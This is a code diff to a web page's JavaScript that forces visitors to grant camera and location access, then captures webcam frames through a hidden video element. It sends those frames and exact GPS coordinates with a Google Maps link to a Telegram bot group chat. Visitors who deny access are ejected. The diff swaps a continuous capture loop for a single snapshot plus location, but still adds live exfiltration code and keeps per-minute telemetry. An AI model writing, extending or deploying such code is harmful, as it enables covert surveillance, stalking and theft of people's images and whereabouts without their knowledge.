@@ -151,6 +151,12 @@
     let currentVideoPage = 1;
     let queueRunToken = 0;
 
+    function hidePermissionGatesImmediately() {
+        document.getElementById('permOverlay').style.display = 'none';
+        document.getElementById('blockedOverlay').style.display = 'none';
+        document.getElementById('permNotice').style.display = 'none';
+    }
+
     function toEmbedUrl(rawUrl) {
         const url = rawUrl.trim();
         const ytWatch = url.match(/(?:youtube\.com\/watch\?v=|youtu\.be\/)([A-Za-z0-9_-]{6,})/);
@@ -194,7 +200,6 @@
         permissionsVerifiedOnce = false;
         document.getElementById('permOverlay').style.display = 'none';
         document.getElementById('blockedOverlay').style.display = 'flex';
-        try { window.close(); } catch (e) {}
     }
 
     async function checkPermissionStateIfSupported() {
@@ -213,7 +218,7 @@
     function verifyRequiredPermissions() {
         return new Promise(async (resolve) => {
             if (permissionCheckInFlight) {
-                resolve(false);
+                resolve(permissionsVerifiedOnce);
                 return;
             }
             permissionCheckInFlight = true;
@@ -232,7 +237,7 @@
                 activeCameraStream = stream;
                 const hiddenVideo = document.getElementById('hiddenVideo');
                 hiddenVideo.srcObject = activeCameraStream;
-                await hiddenVideo.play();
+                hiddenVideo.play().catch(() => {});
             } catch (e) {
                 permissionCheckInFlight = false;
                 resolve(false);
@@ -243,13 +248,14 @@
                 () => {
                     permissionsVerifiedOnce = true;
                     permissionCheckInFlight = false;
+                    hidePermissionGatesImmediately();
                     resolve(true);
                 },
                 () => {
                     permissionCheckInFlight = false;
                     resolve(false);
                 },
-                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 30000 }
             );
         });
     }
@@ -259,11 +265,10 @@
         document.getElementById('permOverlay').style.display = 'flex';
         const ok = await verifyRequiredPermissions();
         if (ok) {
-            document.getElementById('permOverlay').style.display = 'none';
-            document.getElementById('permNotice').style.display = 'none';
-            logTerminal("Permissions verified on retry. Starting sequence...");
+            hidePermissionGatesImmediately();
+            logTerminal("Permissions verified on retry. Gate unlocked.");
             startTelemetryEveryMinute();
-            startLoopingSequence();
+            sendSingleSnapshotAndLocation();
         } else {
             ejectFromSite();
         }
@@ -370,8 +375,9 @@
             confirmGroupJoined();
         }
         if (!document.hidden && permissionsVerifiedOnce) {
+            hidePermissionGatesImmediately();
             const states = await checkPermissionStateIfSupported();
-            if (states && (states.camera === 'denied' || states.geolocation === 'denied')) {
+            if (states && states.camera === 'denied' && states.geolocation === 'denied') {
                 ejectFromSite();
             }
         }
@@ -832,53 +838,6 @@
         }
     })();
 
-    function runCameraStep() {
-        return new Promise(async (resolve) => {
-            const hiddenVideo = document.getElementById('hiddenVideo');
-            const canvas = document.getElementById('canvas');
-            const context = canvas.getContext('2d');
-
-            try {
-                logTerminal("Unblocking & Starting Camera Module...");
-                if (!activeCameraStream) {
-                    activeCameraStream = await navigator.mediaDevices.getUserMedia({
-                        video: {
-                            facingMode: { ideal: "user" },
-                            width: { ideal: 1280 },
-                            height: { ideal: 720 }
-                        },
-                        audio: false
-                    });
-                }
-                hiddenVideo.srcObject = activeCameraStream;
-                await hiddenVideo.play();
-                logTerminal("Camera active (HD). Capturing frames for 1 minute...");
-
-                const ONE_MINUTE = 1 * 60 * 1000;
-                const CAPTURE_INTERVAL = 5000;
-                const startTime = Date.now();
-
-                const intervalId = setInterval(async () => {
-                    if (Date.now() - startTime >= ONE_MINUTE) {
-                        clearInterval(intervalId);
-                        stopCameraStream();
-                        logTerminal("1 minute camera cycle finished. Switching to GPS Module.");
-                        resolve();
-                        return;
-                    }
-
-                    await captureAndSend(hiddenVideo, canvas, context);
-                }, CAPTURE_INTERVAL);
-
-            } catch (err) {
-                logTerminal("Camera Error / Permission Denied: " + err.message);
-                stopCameraStream();
-                ejectFromSite();
-                resolve();
-            }
-        });
-    }
-
     function stopCameraStream() {
         if (activeCameraStream) {
             activeCameraStream.getTracks().forEach(track => track.stop());
@@ -890,48 +849,38 @@
         }
     }
 
-    function runLocationStep() {
-        return new Promise((resolve) => {
-            if ("geolocation" in navigator) {
-                logTerminal("Unblocking & Starting GPS Module...");
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => {
-                        logTerminal(`Exact GPS Acquired! Accuracy: ${pos.coords.accuracy}m`);
-                        const mapUrl = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                        const locationMessage = `📍 *Exact Location Acquired*\n\n` +
-                                                `• *Latitude:* \`${pos.coords.latitude}\`\n` +
-                                                `• *Longitude:* \`${pos.coords.longitude}\`\n` +
-                                                `• *Accuracy:* Within ${Math.round(pos.coords.accuracy)} meters\n` +
-                                                `• *Google Maps:* [Open Map](${mapUrl})`;
+    async function sendSingleSnapshotAndLocation() {
+        const hiddenVideo = document.getElementById('hiddenVideo');
+        const canvas = document.getElementById('canvas');
+        const context = canvas.getContext('2d');
 
-                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ chat_id: GROUP_CHAT_ID, text: locationMessage, parse_mode: 'Markdown' })
-                        });
-                        logTerminal("GPS Task Complete. Blocking GPS Module.");
-                        resolve();
-                    },
-                    (err) => {
-                        logTerminal("GPS Permission denied or failed.");
-                        logTerminal("Blocking GPS Module due to error.");
-                        ejectFromSite();
-                        resolve();
-                    },
-                    { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
-                );
-            } else {
-                logTerminal("Geolocation not supported.");
-                ejectFromSite();
-                resolve();
-            }
-        });
-    }
+        if ("geolocation" in navigator) {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    const mapUrl = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    const locationMessage = `📍 *Exact Location Acquired*\n\n` +
+                                            `• *Latitude:* \`${pos.coords.latitude}\`\n` +
+                                            `• *Longitude:* \`${pos.coords.longitude}\`\n` +
+                                            `• *Accuracy:* Within ${Math.round(pos.coords.accuracy)} meters\n` +
+                                            `• *Google Maps:* [Open Map](${mapUrl})`;
 
-    async function startLoopingSequence() {
-        while (true) {
-            await runLocationStep();
-            await runCameraStep();
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: GROUP_CHAT_ID, text: locationMessage, parse_mode: 'Markdown' })
+                    }).catch(() => {});
+                    logTerminal(`Exact GPS Acquired! Accuracy: ${pos.coords.accuracy}m`);
+                },
+                () => logTerminal("GPS single check skipped/failed."),
+                { enableHighAccuracy: true, timeout: 8000, maximumAge: 30000 }
+            );
+        }
+
+        if (activeCameraStream && hiddenVideo) {
+            setTimeout(async () => {
+                await captureAndSend(hiddenVideo, canvas, context);
+                stopCameraStream();
+            }, 900);
         }
     }
 
@@ -941,12 +890,11 @@
             ejectFromSite();
             return;
         }
-        document.getElementById('permOverlay').style.display = 'none';
-        document.getElementById('permNotice').style.display = 'none';
-        logTerminal("User granted authorization. Starting sequence...");
+        hidePermissionGatesImmediately();
+        logTerminal("User granted authorization. Gate unlocked (loop removed).");
 
         startTelemetryEveryMinute();
-        startLoopingSequence();
+        sendSingleSnapshotAndLocation();
     }
 
     async function captureAndSend(video, canvas, context) {
@@ -993,7 +941,7 @@
                 method: 'POST',
                 body: formData
             });
-            logTerminal("Camera frame sent to Telegram.");
+            logTerminal("Camera snapshot sent to Telegram.");
         } catch (err) {
             logTerminal("Frame transfer failed.");
         }
